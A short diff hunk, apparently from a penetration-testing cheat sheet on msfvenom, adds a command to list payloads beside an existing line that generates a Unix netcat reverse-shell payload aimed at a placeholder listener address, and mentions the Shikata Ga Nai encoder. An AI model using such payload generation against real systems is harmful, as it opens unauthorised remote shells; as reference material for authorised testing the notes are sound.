@@ -12,6 +12,8 @@ https://redteamtutorials.com/2018/10/24/msfvenom-cheatsheet/
 ### Output as Raw
 `msfvenom -p cmd/unix/reverse_netcat lhost=LOCALIP lport=8888 R`
 
+### List payloads
+`msfvenom --list payloads`
 
 # Others
 ### Shikata Ga Nai
